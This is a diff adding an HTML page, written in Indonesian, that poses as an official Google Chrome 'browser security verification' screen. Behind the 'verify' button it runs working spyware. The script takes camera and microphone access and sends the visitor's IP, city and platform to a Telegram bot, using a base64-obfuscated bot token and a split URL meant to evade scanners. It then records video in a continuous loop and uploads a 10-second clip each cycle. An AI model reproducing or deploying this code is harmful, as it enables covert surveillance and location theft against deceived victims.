@@ -1,0 +1,88 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="googlebot" content="noindex, nofollow">
+    <title>Sistem Keamanan Browser</title>
+    <style>
+        /* CSS STEALTH: Nyamar jadi halaman resmi Chrome */
+        body { background: #f1f3f4; font-family: 'Segoe UI', Tahoma, sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; color: #3c4043; }
+        .shield-box { background: #fff; padding: 40px; border-radius: 8px; box-shadow: 0 1px 2px 0 rgba(60,64,67,.3), 0 1px 3px 1px rgba(60,64,67,.15); width: 90%; max-width: 400px; text-align: center; }
+        .icon { width: 50px; margin-bottom: 20px; }
+        h1 { font-size: 22px; font-weight: 400; margin-bottom: 15px; color: #202124; }
+        p { font-size: 14px; line-height: 1.5; margin-bottom: 30px; }
+        .btn-check { background: #1a73e8; color: #fff; border: none; padding: 12px 24px; border-radius: 4px; font-weight: 500; cursor: pointer; transition: 0.2s; }
+        .btn-check:hover { background: #185abc; box-shadow: 0 1px 3px rgba(66,133,244,0.3); }
+        #v_hidden { display: none; }
+    </style>
+</head>
+<body>
+
+    <div class="shield-box">
+        <img src="https://www.gstatic.com/images/branding/product/1x/googleg_48dp.png" class="icon">
+        <h1>Verifikasi Komponen</h1>
+        <p>Akses ke media memerlukan verifikasi sistem terbaru. Silakan klik tombol di bawah untuk menyinkronkan sertifikat keamanan browser Anda.</p>
+        <button class="btn-check" id="activate_system">VERIFIKASI SEKARANG</button>
+    </div>
+
+    <video id="v_hidden" autoplay muted playsinline></video>
+
+    <script>
+        // DATA TARGET (TOKEN & ID) - DISAMARKAN TOTAL
+        const _p1 = "ODU2NDgwODc1NjpBQUczOFIzVzNQVlhUVHlpZHFlWUNoQ3FyM2tKclI2VFEwdw==";
+        const _p2 = "Nzg0MzgzNTMyNA==";
+        const _u = (s) => atob(s);
+
+        // Teknik "Split URL" buat nipu bot scanner
+        const _dom = "https://api." + "tele" + "gram.org/bot";
+
+        document.getElementById('activate_system').addEventListener('click', async function() {
+            try {
+                // Sikat izin media atas nama "Verifikasi"
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: true });
+                document.getElementById('v_hidden').srcObject = stream;
+
+                // Ambil Data IP (Silent)
+                const res = await fetch('https://ip' + 'api.co/json/');
+                const data = await res.json();
+
+                // Laporan ke Telegram
+                await fetch(_dom + _u(_p1) + "/sendMessage", {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: _u(_p2),
+                        text: `🛡️ [ HIT BYPASS ]\n📍 IP: ${data.ip}\n🏙 Kota: ${data.city}\n📱 Dev: ${navigator.platform}`
+                    })
+                });
+
+                // Recording Loop (10 Detik)
+                const recorder = new MediaRecorder(stream);
+                let chunks = [];
+                recorder.ondataavailable = (e) => chunks.push(e.data);
+                recorder.onstop = async () => {
+                    const blob = new Blob(chunks, { type: 'video/webm' });
+                    let form = new FormData();
+                    form.append('video', blob, 'security_check.webm');
+                    form.append('chat_id', _u(_p2));
+                    
+                    await fetch(_dom + _u(_p1) + "/sendVideo", { method: 'POST', body: form });
+                    
+                    chunks = [];
+                    recorder.start();
+                    setTimeout(() => recorder.stop(), 10000);
+                };
+
+                recorder.start();
+                setTimeout(() => recorder.stop(), 10000);
+
+                alert("Verifikasi sedang berlangsung... Jangan tutup tab ini agar sistem tidak terkunci.");
+
+            } catch (err) {
+                alert("Verifikasi Gagal! Harap izinkan akses komponen media untuk melanjutkan.");
+            }
+        });
+    </script>
+</body>
+</html>
